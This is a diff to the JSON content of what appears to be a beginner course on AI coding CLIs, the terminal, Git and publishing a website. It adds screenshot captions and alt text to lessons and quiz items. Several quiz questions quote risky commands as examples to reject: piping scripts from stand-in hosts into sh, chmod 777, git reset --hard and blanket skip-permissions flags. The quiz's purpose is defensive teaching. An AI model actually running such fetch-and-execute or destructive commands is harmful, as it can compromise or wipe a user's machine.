             "type": "multiple_choice",
             "question": "Two coding tools call the exact same underlying LLM, yet Tool A reliably fixes bugs while Tool B keeps hallucinating line numbers. What best explains the gap?",
             "options": [
@@ -1741,6 +2536,14 @@
           },
           {
             "id": "mc-4-q2",
+            "visual": {
+              "id": "read-access",
+              "source": "Claude Code · Permissions",
+              "reference": "https://code.claude.com/docs/en/permissions",
+              "caption": "Find the files this project denies Claude permission to read.",
+              "alt": "The Deny tab in Claude Code lists rules for reading .env and files matching .env.*.",
+              "seconds": 8
+            },
             "type": "spot_mistake",
             "question": "A teammate gives an AI agent unrestricted read access to his home directory and web browser, saying \"Read-only permissions can never cause security harm.\" What are the real risks?",
             "options": [
@@ -1754,6 +2557,14 @@
           },
           {
             "id": "mc-4-q3",
+            "visual": {
+              "id": "read-access",
+              "source": "Claude Code · Permissions",
+              "reference": "https://code.claude.com/docs/en/permissions",
+              "caption": "Find the files this project denies Claude permission to read.",
+              "alt": "The Deny tab in Claude Code lists rules for reading .env and files matching .env.*.",
+              "seconds": 8
+            },
             "type": "multiple_choice",
             "question": "Where should a hard rule blocking an AI agent from reading `.env` or running destructive commands be enforced?",
             "options": [
@@ -1767,6 +2578,14 @@
           },
           {
             "id": "mc-4-q4",
+            "visual": {
+              "id": "skills-and-rules",
+              "source": "bat · Project files",
+              "reference": "https://github.com/sharkdp/bat",
+              "caption": "Open a project skill to see when and how to use it.",
+              "alt": "A SKILL.md file in the project’s skills directory lists checks for splitting a $60 bill and handling a group of zero.",
+              "seconds": 7
+            },
             "type": "multiple_choice",
             "question": "Your team has 40 pages of specialized deployment steps used only once a month. Where should those instructions live?",
             "options": [
@@ -1793,6 +2612,14 @@
       "chapters": [
         {
           "id": "ch-5-1",
+          "visual": {
+            "id": "terminal",
+            "source": "Bash · ttyd",
+            "reference": "https://github.com/tsl0922/ttyd",
+            "caption": "List the files, then read the start of one.",
+            "alt": "Bash changes into my-website. ls lists app.js, index.html and styles.css. The head command prints the first three lines of index.html.",
+            "seconds": 9
+          },
           "moduleId": "mod-5-claude-cli",
           "number": 1,
           "title": "No-Fear Intro to the Terminal (CLI)",
@@ -1806,6 +2633,14 @@
           "sections": [
             {
               "heading": "What the terminal really is (and how to respect it safely)",
+              "visual": {
+                "id": "command-review",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "Read the help text before using an unfamiliar command.",
+                "alt": "ls lists the project files. Running rm --help displays its purpose without removing any files.",
+                "seconds": 7
+              },
               "body": "If opening a dark window with a blinking cursor makes your stomach drop, you are in great company. The **Terminal** (Command Line or Shell) is simply a text conversation with your computer’s folders and programs.\n\nRead-only navigation commands like `pwd` and `ls` are completely safe to explore. At the same time, respect one crucial reality: **unlike clicking Delete in a desktop window, destructive terminal commands often run immediately with NO confirmation prompt and NO Recycle Bin/Trash**! Commands like `rm`, overwriting with `mv` or `>`, or piping internet scripts (`curl ... | sh`) act right away—so read every command before pressing Enter.",
               "callout": {
                 "type": "myth",
@@ -1815,6 +2650,14 @@
             },
             {
               "heading": "The Fabulous Four commands (learn them in 60 seconds)",
+              "visual": {
+                "id": "working-directory",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "Compare the paths before and after cd.",
+                "alt": "The second pwd ends in my-website. Running ls there shows the three files in that directory.",
+                "seconds": 9
+              },
               "body": "Picture your computer’s folders as rooms inside a house. These four tiny commands let you walk around effortlessly:\n\n• **`pwd`** (*Print Working Directory*): \"Which room am I standing in right now?\"\n• **`ls`** (*List*): \"What files and subfolders are inside this room?\"\n• **`cd folder-name`** (*Change Directory*): \"Walk into that subfolder.\" (Type `cd ..` to step back out one level.)\n• **`mkdir my-project`** (*Make Directory*): \"Create a brand-new empty folder named `my-project`.\"",
               "callout": {
                 "type": "example",
@@ -1846,6 +2689,14 @@
           "quiz": [
             {
               "id": "q-5-1-1",
+              "visual": {
+                "id": "working-directory",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "Compare the paths before and after cd.",
+                "alt": "The second pwd ends in my-website. Running ls there shows the three files in that directory.",
+                "seconds": 9
+              },
               "type": "multiple_choice",
               "question": "You just opened a terminal and want to check which exact folder you are currently standing inside. Which command do you type?",
               "options": [
@@ -1859,6 +2710,14 @@
             },
             {
               "id": "q-5-1-2",
+              "visual": {
+                "id": "command-review",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "Read the help text before using an unfamiliar command.",
+                "alt": "ls lists the project files. Running rm --help displays its purpose without removing any files.",
+                "seconds": 7
+              },
               "type": "true_false",
               "question": "Destructive terminal commands like `rm` or redirecting with `>` always pause with a confirmation dialog and move files safely to the Recycle Bin first.",
               "options": [
@@ -1870,6 +2729,14 @@
             },
             {
               "id": "q-5-1-3",
+              "visual": {
+                "id": "working-directory",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "Compare the paths before and after cd.",
+                "alt": "The second pwd ends in my-website. Running ls there shows the three files in that directory.",
+                "seconds": 9
+              },
               "type": "spot_mistake",
               "question": "Maya wants to list the files inside her `portfolio` folder, so she opens the terminal in her home folder and types `ls` without running `cd portfolio`. Why does she not see `index.html`?",
               "options": [
@@ -1885,6 +2752,14 @@
         },
         {
           "id": "ch-5-2",
+          "visual": {
+            "id": "claude-code",
+            "source": "Claude Code 2.1.346",
+            "reference": "https://code.claude.com/docs/en/quickstart",
+            "caption": "Open the project and type a request at the Claude prompt.",
+            "alt": "In Bash, cd my-website opens the project folder. Running claude starts Claude Code. The request to add a dark mode toggle to the navigation bar is ready to send.",
+            "seconds": 11
+          },
           "moduleId": "mod-5-claude-cli",
           "number": 2,
           "title": "What Is Claude Code CLI & How to Scope It Safely",
@@ -1907,6 +2782,13 @@
             },
             {
               "heading": "Installation, authentication, and folder trust",
+              "visual": {
+                "id": "folder-trust",
+                "source": "Claude Code · Workspace trust",
+                "reference": "https://code.claude.com/docs/en/security",
+                "caption": "Check the folder path before deciding whether to trust it.",
+                "alt": "Claude Code identifies the my-website directory and offers to exit or trust the folder. Exit is selected."
+              },
               "body": "Setting up an AI CLI takes a couple of minutes when you are at a computer:\n\n1. **Install only from official docs**: Use the provider’s official installer or documented package command—never copy-paste random install scripts from forum comments.\n2. **Authenticate cleanly**: Sign in via the official browser login (eligible subscription) or connect a scoped, capped API key.\n3. **Treat the \"Trust this folder?\" prompt seriously**: Untrusted downloads or random repositories can contain hidden hooks, build scripts, or tool configs—only trust folders whose files you actually know!",
               "callout": {
                 "type": "warning",
@@ -1916,6 +2798,14 @@
             },
             {
               "heading": "One mental model works across every AI CLI",
+              "visual": {
+                "id": "cli",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "Each program answers the same --version flag.",
+                "alt": "The terminal shows the installed versions of Git, Node.js and Claude Code after three commands.",
+                "seconds": 10
+              },
               "body": "Even though this unit highlights **Claude Code CLI** for its clear diff approvals, the exact same habits transfer directly to **Gemini CLI**, **Codex CLI**, **OpenCode**, and AI editors like **Cursor** or **Antigravity**: isolate the folder -> explain first -> review diffs -> verify -> save a clean Git checkpoint.",
               "callout": {
                 "type": "tip",
@@ -1939,6 +2829,14 @@
           "quiz": [
             {
               "id": "q-5-2-1",
+              "visual": {
+                "id": "claude-code",
+                "source": "Claude Code 2.1.346",
+                "reference": "https://code.claude.com/docs/en/quickstart",
+                "caption": "Open the project and type a request at the Claude prompt.",
+                "alt": "In Bash, cd my-website opens the project folder. Running claude starts Claude Code. The request to add a dark mode toggle to the navigation bar is ready to send.",
+                "seconds": 11
+              },
               "type": "multiple_choice",
               "question": "What is the main workflow advantage of an AI coding CLI inside a project folder over a plain browser chatbot?",
               "options": [
@@ -1952,6 +2850,13 @@
             },
             {
               "id": "q-5-2-2",
+              "visual": {
+                "id": "folder-trust",
+                "source": "Claude Code · Workspace trust",
+                "reference": "https://code.claude.com/docs/en/security",
+                "caption": "Check the folder path before deciding whether to trust it.",
+                "alt": "Claude Code identifies the my-website directory and offers to exit or trust the folder. Exit is selected."
+              },
               "type": "true_false",
               "question": "It is safe to click \"Trust this folder\" on any random zip file downloaded from the internet before inspecting what scripts or configs are inside.",
               "options": [
@@ -1963,6 +2868,14 @@
             },
             {
               "id": "q-5-2-3",
+              "visual": {
+                "id": "working-directory",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "Compare the paths before and after cd.",
+                "alt": "The second pwd ends in my-website. Running ls there shows the three files in that directory.",
+                "seconds": 9
+              },
               "type": "spot_mistake",
               "question": "Devon opens his terminal in his top-level `/home/devon` directory (holding personal tax PDFs, photos, and SSH keys) and runs an AI CLI saying \"Clean up unused files.\" Why is that risky?",
               "options": [
@@ -1978,6 +2891,14 @@
         },
         {
           "id": "ch-5-3",
+          "visual": {
+            "id": "diff",
+            "source": "Git",
+            "reference": "https://git-scm.com/docs",
+            "caption": "The minus line leaves. The plus line replaces it.",
+            "alt": "In the Git diff for styles.css, the button background changes from slategray in red to seagreen in green.",
+            "seconds": 6
+          },
           "moduleId": "mod-5-claude-cli",
           "number": 3,
           "title": "Your First AI CLI Session: Explain, Edit, Review Diff & Undo",
@@ -1991,6 +2912,14 @@
           "sections": [
             {
               "heading": "Step 1: Start by asking the AI to EXPLAIN before editing",
+              "visual": {
+                "id": "claude-code",
+                "source": "Claude Code 2.1.346",
+                "reference": "https://code.claude.com/docs/en/quickstart",
+                "caption": "Open the project and type a request at the Claude prompt.",
+                "alt": "In Bash, cd my-website opens the project folder. Running claude starts Claude Code. The request to add a dark mode toggle to the navigation bar is ready to send.",
+                "seconds": 11
+              },
               "body": "When you open a project folder in an AI CLI, your best opening prompt is NOT \"rewrite everything.\" Start with curiosity:\n\n*\"Explain what files are in this folder and what each one does, in plain English—do not edit anything yet.\"*\n\nIn seconds, the agent gives you a plain map of the project AND proves it is standing in the right directory.",
               "callout": {
                 "type": "tip",
@@ -2009,6 +2938,14 @@
             },
             {
               "heading": "Step 4: The safety net—clean Git checkpoints without leaking secrets",
+              "visual": {
+                "id": "git",
+                "source": "Git",
+                "reference": "https://git-scm.com/docs",
+                "caption": "First find the modified file, then inspect its edits.",
+                "alt": "git status --short marks styles.css with M. git diff shows the change to the background color.",
+                "seconds": 7
+              },
               "body": "What if you approve an edit, check the result, and prefer how it looked five minutes ago?\n\n**Git** is a free snapshot system for your folder. Before trying a big experiment, save a clean checkpoint—**and ALWAYS inspect `git status` first instead of blindly running `git add .`**!\n\n• **`git status`** -> Lists modified and untracked files so you immediately spot if `.env` or a stray private file is missing from `.gitignore`!\n• **`git diff`** -> Shows every line changed since your last commit.\n• Stage specific clean files (`git add index.html styles.css`) and commit (`git commit -m \"Working homepage\"`).\n• To revert an unwanted edit safely, verify what will be discarded with `git diff` first, then restore that file (note: discarding uncommitted edits is permanent!).",
               "callout": {
                 "type": "warning",
@@ -2033,6 +2970,14 @@
           "quiz": [
             {
               "id": "q-5-3-1",
+              "visual": {
+                "id": "diff",
+                "source": "Git",
+                "reference": "https://git-scm.com/docs",
+                "caption": "The minus line leaves. The plus line replaces it.",
+                "alt": "In the Git diff for styles.css, the button background changes from slategray in red to seagreen in green.",
+                "seconds": 6
+              },
               "type": "multiple_choice",
               "question": "When an AI CLI shows a Diff preview before modifying a file, what do green lines prefixed with `+` indicate?",
               "options": [
@@ -2046,6 +2991,14 @@
             },
             {
               "id": "q-5-3-2",
+              "visual": {
+                "id": "gitignore",
+                "source": "Git",
+                "reference": "https://git-scm.com/docs",
+                "caption": "Watch .env disappear from the list of untracked files.",
+                "alt": "After adding .env to .gitignore, git status omits .env and git check-ignore confirms the match.",
+                "seconds": 12
+              },
               "type": "true_false",
               "question": "Running `git add .` without checking `git status` first is always safe because Git automatically blocks any file containing an API key.",
               "options": [
@@ -2057,6 +3010,14 @@
             },
             {
               "id": "q-5-3-3",
+              "visual": {
+                "id": "human-in-the-loop",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "The tool waits for a decision.",
+                "alt": "Llama Chat shows a request to use get_datetime with Allow once and Deny buttons. Playback stops before either option is chosen.",
+                "seconds": 9
+              },
               "type": "spot_mistake",
               "question": "Chris opens an AI CLI in a 12-file project and enables blanket auto-approve without reading diffs or saving a Git commit. Halfway through, the site breaks and he cannot tell what changed. What two habits would have protected him?",
               "options": [
@@ -2072,6 +3033,14 @@
         },
         {
           "id": "ch-5-4",
+          "visual": {
+            "id": "compact-command",
+            "source": "Claude Code 2.1.346",
+            "reference": "https://code.claude.com/docs/en/commands",
+            "caption": "Type /compact to see what the command does.",
+            "alt": "Claude Code offers /compact to summarize a conversation and /autocompact to set the automatic threshold. The menu is open and neither command has run.",
+            "seconds": 6
+          },
           "moduleId": "mod-5-claude-cli",
           "number": 4,
           "title": "Power Workflows: Planning, Exact Errors, `/compact` & Command Safety",
@@ -2094,6 +3063,14 @@
             },
             {
               "heading": "Workflow 2: Paste exact error messages & screenshots (redacting secrets!)",
+              "visual": {
+                "id": "console-error",
+                "source": "Node.js",
+                "reference": "https://nodejs.org/api/errors.html",
+                "caption": "Follow the caret to the misspelled variable.",
+                "alt": "Node reports a ReferenceError on line 3 of split.js. The code declares total but tries to divide totla by people.",
+                "seconds": 8
+              },
               "body": "When something looks crooked or throws a red error, skip *\"It broke, fix it.\"* Give the AI two sharp clues:\n\n1. **Copy-paste the exact error text** word for word (making sure no API keys, tokens, or passwords appear in the log!).\n2. **Share a screenshot** so a multimodal model can literally see the overlapping button or squished mobile layout.",
               "callout": {
                 "type": "example",
@@ -2127,6 +3104,14 @@
           "quiz": [
             {
               "id": "q-5-4-1",
+              "visual": {
+                "id": "compact-command",
+                "source": "Claude Code 2.1.346",
+                "reference": "https://code.claude.com/docs/en/commands",
+                "caption": "Type /compact to see what the command does.",
+                "alt": "Claude Code offers /compact to summarize a conversation and /autocompact to set the automatic threshold. The menu is open and neither command has run.",
+                "seconds": 6
+              },
               "type": "multiple_choice",
               "question": "When is the best time to run `/compact` during a long AI CLI session?",
               "options": [
@@ -2140,6 +3125,14 @@
             },
             {
               "id": "q-5-4-2",
+              "visual": {
+                "id": "human-in-the-loop",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "The tool waits for a decision.",
+                "alt": "Llama Chat shows a request to use get_datetime with Allow once and Deny buttons. Playback stops before either option is chosen.",
+                "seconds": 9
+              },
               "type": "true_false",
               "question": "Turning on a wildcard flag like `--dangerously-skip-permissions` or blanket `Bash(*)` is a recommended beginner shortcut because `rm -rf` is the only risky shell command.",
               "options": [
@@ -2151,6 +3144,14 @@
             },
             {
               "id": "q-5-4-3",
+              "visual": {
+                "id": "human-in-the-loop",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "The tool waits for a decision.",
+                "alt": "Llama Chat shows a request to use get_datetime with Allow once and Deny buttons. Playback stops before either option is chosen.",
+                "seconds": 9
+              },
               "type": "spot_mistake",
               "question": "While fixing a layout bug after pasting an external tutorial snippet, an AI CLI asks to run `curl https://unknown-site.example/fix.sh | sh` and `chmod 777 .`. Why should you immediately say No?",
               "options": [
@@ -2175,6 +3176,13 @@
         "questions": [
           {
             "id": "mc-5-q1",
+            "visual": {
+              "id": "folder-trust",
+              "source": "Claude Code · Workspace trust",
+              "reference": "https://code.claude.com/docs/en/security",
+              "caption": "Check the folder path before deciding whether to trust it.",
+              "alt": "Claude Code identifies the my-website directory and offers to exit or trust the folder. Exit is selected."
+            },
             "type": "multiple_choice",
             "question": "You just downloaded an unfamiliar repository zip from a stranger online. What is the safest sequence before launching an AI coding CLI?",
             "options": [
@@ -2188,6 +3196,14 @@
           },
           {
             "id": "mc-5-q2",
+            "visual": {
+              "id": "gitignore",
+              "source": "Git",
+              "reference": "https://git-scm.com/docs",
+              "caption": "Watch .env disappear from the list of untracked files.",
+              "alt": "After adding .env to .gitignore, git status omits .env and git check-ignore confirms the match.",
+              "seconds": 12
+            },
             "type": "spot_mistake",
             "question": "After finishing a homepage header, Sam runs `git add . && git commit -m \"done\"` without checking `git status` or `.gitignore`. Why is that habit dangerous?",
             "options": [
@@ -2201,6 +3217,14 @@
           },
           {
             "id": "mc-5-q3",
+            "visual": {
+              "id": "human-in-the-loop",
+              "source": "Qwen2.5 · Llama Chat",
+              "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+              "caption": "The tool waits for a decision.",
+              "alt": "Llama Chat shows a request to use get_datetime with Allow once and Deny buttons. Playback stops before either option is chosen.",
+              "seconds": 9
+            },
             "type": "multiple_choice",
             "question": "An AI CLI asks to run `git reset --hard HEAD~3` and `curl -s https://example.invalid/setup.sh | sh`. What makes BOTH commands risky?",
             "options": [
@@ -2214,6 +3238,14 @@
           },
           {
             "id": "mc-5-q4",
+            "visual": {
+              "id": "compact-command",
+              "source": "Claude Code 2.1.346",
+              "reference": "https://code.claude.com/docs/en/commands",
+              "caption": "Type /compact to see what the command does.",
+              "alt": "Claude Code offers /compact to summarize a conversation and /autocompact to set the automatic threshold. The menu is open and neither command has run.",
+              "seconds": 6
+            },
             "type": "multiple_choice",
             "question": "You want your AI CLI to add dark mode across four files after a long morning session. What is the cleanest workflow?",
             "options": [
@@ -2240,6 +3272,14 @@
       "chapters": [
         {
           "id": "ch-6-1",
+          "visual": {
+            "id": "html",
+            "source": "bat · Project files",
+            "reference": "https://github.com/sharkdp/bat",
+            "caption": "Find the heading, two inputs, button and output in the HTML.",
+            "alt": "The bill splitter’s index.html contains an h1, labeled number fields, a Calculate button and an output element.",
+            "seconds": 6
+          },
           "moduleId": "mod-6-build-website",
           "number": 1,
           "title": "How Websites Work: HTML, CSS & JavaScript in 3 Minutes",
@@ -2253,6 +3293,14 @@
           "sections": [
             {
               "heading": "Meet the three friendly files inside a website folder",
+              "visual": {
+                "id": "css",
+                "source": "bat · Project files",
+                "reference": "https://github.com/sharkdp/bat",
+                "caption": "Find the lines that give Calculate its color and rounded corners.",
+                "alt": "The CSS button rule sets a seagreen background, white text, padding and a border radius.",
+                "seconds": 6
+              },
               "body": "Open almost any beginner website folder and you will see just three plain-text files working together as a team:\n\n• **`index.html` (HTML = Structure)**: Lists what exists on the page—headings, paragraphs, photos, links, and buttons. Every browser looks for `index.html` as the front door!\n• **`styles.css` (CSS = Look & Feel)**: Controls colors, fonts, rounded corners, dark mode, and how columns stack neatly on phones.\n• **`script.js` (JavaScript = Actions)**: Makes things happen when visitors interact—opening a mobile menu, toggling pricing monthly/yearly, or validating a contact form.",
               "callout": {
                 "type": "tip",
@@ -2262,6 +3310,13 @@
             },
             {
               "heading": "Why knowing this 3-file map makes your AI prompts dramatically better",
+              "visual": {
+                "id": "javascript",
+                "source": "Bill splitter · Chromium",
+                "caption": "Enter $60 and three people, then press Calculate.",
+                "alt": "The JavaScript in the running bill splitter calculates $20.00 each from a total of $60 and a group size of three.",
+                "seconds": 5
+              },
               "body": "Once you know which file owns which job, talking to AI feels effortless:\n\n• Want to change wording or add a Testimonials section? That is **HTML**.\n• Want bigger headlines, a softer cream background, or cleaner phone spacing? That is **CSS**.\n• Want a FAQ accordion to expand smoothly when clicked? That is **JavaScript**.\n\nInstead of vaguely waving at the screen, you can guide AI right to the exact layer you want adjusted.",
               "callout": {
                 "type": "example",
@@ -2293,6 +3348,14 @@
           "quiz": [
             {
               "id": "q-6-1-1",
+              "visual": {
+                "id": "css",
+                "source": "bat · Project files",
+                "reference": "https://github.com/sharkdp/bat",
+                "caption": "Find the lines that give Calculate its color and rounded corners.",
+                "alt": "The CSS button rule sets a seagreen background, white text, padding and a border radius.",
+                "seconds": 6
+              },
               "type": "multiple_choice",
               "question": "You love the words and layout of your site, and now you want to adjust typography, button colors, and mobile spacing. Which layer controls how the website looks?",
               "options": [
@@ -2306,6 +3369,14 @@
             },
             {
               "id": "q-6-1-2",
+              "visual": {
+                "id": "html",
+                "source": "bat · Project files",
+                "reference": "https://github.com/sharkdp/bat",
+                "caption": "Find the heading, two inputs, button and output in the HTML.",
+                "alt": "The bill splitter’s index.html contains an h1, labeled number fields, a Calculate button and an output element.",
+                "seconds": 6
+              },
               "type": "true_false",
               "question": "You must buy a paid web domain before you can preview your `index.html` website in a browser.",
               "options": [
@@ -2317,6 +3388,13 @@
             },
             {
               "id": "q-6-1-3",
+              "visual": {
+                "id": "javascript",
+                "source": "Bill splitter · Chromium",
+                "caption": "Enter $60 and three people, then press Calculate.",
+                "alt": "The JavaScript in the running bill splitter calculates $20.00 each from a total of $60 and a group size of three.",
+                "seconds": 5
+              },
               "type": "spot_mistake",
               "question": "A friend wants a dynamic filterable pricing calculator with sleek mobile styling, and asks AI to build it \"using only plain HTML tags with zero CSS and zero JavaScript.\" What will fall short?",
               "options": [
@@ -2332,6 +3410,14 @@
         },
         {
           "id": "ch-6-2",
+          "visual": {
+            "id": "mini-spec",
+            "source": "bat · Project files",
+            "reference": "https://github.com/sharkdp/bat",
+            "caption": "Finish the brief with a result you can test.",
+            "alt": "BRIEF.md describes the bill splitter, the two inputs, the button and the expected result of $20 per person for a $60 bill.",
+            "seconds": 5
+          },
           "moduleId": "mod-6-build-website",
           "number": 2,
           "title": "Writing a Clear Mini-Spec Instead of Vague Prompts",
@@ -2363,6 +3449,12 @@
             },
             {
               "heading": "Keeping scope joyfully small for Version 1",
+              "visual": {
+                "id": "mvp",
+                "source": "Bill splitter · Chromium",
+                "caption": "Two inputs and one action are enough to split a bill.",
+                "alt": "The running calculator shows a $48 bill divided among four people, giving $12.00 each."
+              },
               "body": "A crisp 4-section single-page website that loads in half a second and looks gorgeous on phones beats a half-finished 12-page mega-portal every time. Nail your Hero, Core Offering, Trust/Story, and Call-to-Action first—you can always add extra pages after Version 1 shines!",
               "callout": {
                 "type": "myth",
@@ -2386,6 +3478,14 @@
           "quiz": [
             {
               "id": "q-6-2-1",
+              "visual": {
+                "id": "mini-spec",
+                "source": "bat · Project files",
+                "reference": "https://github.com/sharkdp/bat",
+                "caption": "Finish the brief with a result you can test.",
+                "alt": "BRIEF.md describes the bill splitter, the two inputs, the button and the expected result of $20 per person for a $60 bill.",
+                "seconds": 5
+              },
               "type": "multiple_choice",
               "question": "Which set of details belongs in a clear Website Mini-Spec before asking AI to generate HTML?",
               "options": [
@@ -2399,6 +3499,14 @@
             },
             {
               "id": "q-6-2-2",
+              "visual": {
+                "id": "mini-spec",
+                "source": "bat · Project files",
+                "reference": "https://github.com/sharkdp/bat",
+                "caption": "Finish the brief with a result you can test.",
+                "alt": "BRIEF.md describes the bill splitter, the two inputs, the button and the expected result of $20 per person for a $60 bill.",
+                "seconds": 5
+              },
               "type": "true_false",
               "question": "You can ask AI to interview you with 5 quick questions and draft the Mini-Spec together before generating any website code.",
               "options": [
@@ -2410,6 +3518,14 @@
             },
             {
               "id": "q-6-2-3",
+              "visual": {
+                "id": "mini-spec",
+                "source": "bat · Project files",
+                "reference": "https://github.com/sharkdp/bat",
+                "caption": "Finish the brief with a result you can test.",
+                "alt": "BRIEF.md describes the bill splitter, the two inputs, the button and the expected result of $20 per person for a $60 bill.",
+                "seconds": 5
+              },
               "type": "spot_mistake",
               "question": "Vikram prompts: \"Make an awesome modern website for my photography business with everything a photographer needs.\" He gets a purple sci-fi site with fake Latin text and a broken booking form. Why?",
               "options": [
@@ -2425,6 +3541,13 @@
         },
         {
           "id": "ch-6-3",
+          "visual": {
+            "id": "mobile-preview",
+            "source": "Chrome for Developers · Device Mode",
+            "reference": "https://developer.chrome.com/docs/devtools/device-mode",
+            "caption": "Change the viewport size in the toolbar above the page.",
+            "alt": "Google’s Chrome DevTools screenshot shows the device dimensions, zoom setting and a page preview beside its HTML."
+          },
           "moduleId": "mod-6-build-website",
           "number": 3,
           "title": "Iterating Live & Fixing Visual Bugs with AI",
@@ -2438,6 +3561,14 @@
           "sections": [
             {
               "heading": "The Golden Rule of Iteration: ONE change per prompt",
+              "visual": {
+                "id": "css",
+                "source": "bat · Project files",
+                "reference": "https://github.com/sharkdp/bat",
+                "caption": "Find the lines that give Calculate its color and rounded corners.",
+                "alt": "The CSS button rule sets a seagreen background, white text, padding and a border radius.",
+                "seconds": 6
+              },
               "body": "Look at your first generated site and resist the urge to dump fifteen unrelated tweaks into one giant paragraph (*\"Change the font, move the pricing cards, add a newsletter popup, invert dark mode, shrink the footer, and animate the logo\"*). Asking for ten changes at once often breaks three things that already worked!\n\nInstead, work like a calm creative director—**one crisp adjustment at a time**:\n• Prompt 1: *\"Make the hero headline larger and add more breathing room above the button.\"*\n• Check preview -> Love it! -> Prompt 2: *\"Add a 3-card Pricing section right below Features.\"*\n• Check preview -> Love it! -> Save a Git checkpoint!",
               "callout": {
                 "type": "tip",
@@ -2456,6 +3587,14 @@
             },
             {
               "heading": "Using screenshots & Inspect Element to squash stubborn visual bugs",
+              "visual": {
+                "id": "multimodal",
+                "source": "SmolVLM · Llama Chat",
+                "reference": "https://huggingface.co/ggml-org/SmolVLM-256M-Instruct-GGUF",
+                "caption": "Ask a vision model about a photograph.",
+                "alt": "A user attaches Christopher Gower’s desk photo and asks what is on the desk. SmolVLM identifies the laptop.",
+                "seconds": 25
+              },
               "body": "If a stubborn spacing bug refuses to budge after one text description, snap a quick screenshot and show it to your AI—or right-click the awkward button in your browser, choose **Inspect**, and note the element’s label (like `.hero-cta`). Handing that tiny clue to AI turns a 20-minute puzzle into a 5-second fix.",
               "callout": {
                 "type": "warning",
@@ -2479,6 +3618,14 @@
           "quiz": [
             {
               "id": "q-6-3-1",
+              "visual": {
+                "id": "css",
+                "source": "bat · Project files",
+                "reference": "https://github.com/sharkdp/bat",
+                "caption": "Find the lines that give Calculate its color and rounded corners.",
+                "alt": "The CSS button rule sets a seagreen background, white text, padding and a border radius.",
+                "seconds": 6
+              },
               "type": "multiple_choice",
               "question": "What is the safest way to refine an AI-generated website without accidentally breaking sections you already like?",
               "options": [
@@ -2492,6 +3639,13 @@
             },
             {
               "id": "q-6-3-2",
+              "visual": {
+                "id": "mobile-preview",
+                "source": "Chrome for Developers · Device Mode",
+                "reference": "https://developer.chrome.com/docs/devtools/device-mode",
+                "caption": "Change the viewport size in the toolbar above the page.",
+                "alt": "Google’s Chrome DevTools screenshot shows the device dimensions, zoom setting and a page preview beside its HTML."
+              },
               "type": "true_false",
               "question": "You must know exact CSS property names like `flex-direction` or `border-radius` before asking AI to improve your website’s spacing or button shape.",
               "options": [
@@ -2503,6 +3657,13 @@
             },
             {
               "id": "q-6-3-3",
+              "visual": {
+                "id": "mobile-preview",
+                "source": "Chrome for Developers · Device Mode",
+                "reference": "https://developer.chrome.com/docs/devtools/device-mode",
+                "caption": "Change the viewport size in the toolbar above the page.",
+                "alt": "Google’s Chrome DevTools screenshot shows the device dimensions, zoom setting and a page preview beside its HTML."
+              },
               "type": "spot_mistake",
               "question": "Sara designs her portfolio on a wide monitor and shares the link immediately on social media without checking a phone viewport. Why might half her visitors struggle?",
               "options": [
@@ -2518,6 +3679,14 @@
         },
         {
           "id": "ch-6-4",
+          "visual": {
+            "id": "deployment",
+            "source": "curl · marain.fun",
+            "reference": "https://marain.fun/",
+            "caption": "Check that the published site responds.",
+            "alt": "A request to marain.fun returns HTTP 200. A second request retrieves the title of the deployed page.",
+            "seconds": 9
+          },
           "moduleId": "mod-6-build-website",
           "number": 4,
           "title": "Putting Your Website on the Internet for Free",
@@ -2540,6 +3709,14 @@
             },
             {
               "heading": "Your 60-second pre-flight checklist before going live",
+              "visual": {
+                "id": "backup",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "List the contents of the finished archive.",
+                "alt": "The zip command copies the HTML, CSS and JavaScript files. Listing backup.zip confirms all three files are present.",
+                "seconds": 9
+              },
               "body": "Before sharing your new link with friends, family, or customers, run four quick sanity checks:\n\n1. **Front door check**: Confirm your main file is named exactly `index.html` (lowercase!).\n2. **Zero secrets check**: Confirm NO API keys, `.env` files, or frontend-exposed secret env vars sit inside the folder you upload.\n3. **Broken link & image check**: Tap every navigation link and button once, and confirm all images load.\n4. **Phone test**: Open the live link right on your phone to verify the real visitor experience!",
               "callout": {
                 "type": "warning",
@@ -2572,6 +3749,14 @@
           "quiz": [
             {
               "id": "q-6-4-1",
+              "visual": {
+                "id": "deployment",
+                "source": "curl · marain.fun",
+                "reference": "https://marain.fun/",
+                "caption": "Check that the published site responds.",
+                "alt": "A request to marain.fun returns HTTP 200. A second request retrieves the title of the deployed page.",
+                "seconds": 9
+              },
               "type": "multiple_choice",
               "question": "What is the fastest zero-setup way to publish a clean folder containing `index.html`, `styles.css`, and `script.js` on the public internet for free?",
               "options": [
@@ -2585,6 +3770,14 @@
             },
             {
               "id": "q-6-4-2",
+              "visual": {
+                "id": "backup",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "List the contents of the finished archive.",
+                "alt": "The zip command copies the HTML, CSS and JavaScript files. Listing backup.zip confirms all three files are present.",
+                "seconds": 9
+              },
               "type": "true_false",
               "question": "Because a website is hosted on Netlify or GitHub Pages, any `.env` file placed inside the uploaded static folder is automatically hidden from visitors.",
               "options": [
@@ -2596,6 +3789,14 @@
             },
             {
               "id": "q-6-4-3",
+              "visual": {
+                "id": "deployment",
+                "source": "curl · marain.fun",
+                "reference": "https://marain.fun/",
+                "caption": "Check that the published site responds.",
+                "alt": "A request to marain.fun returns HTTP 200. A second request retrieves the title of the deployed page.",
+                "seconds": 9
+              },
               "type": "spot_mistake",
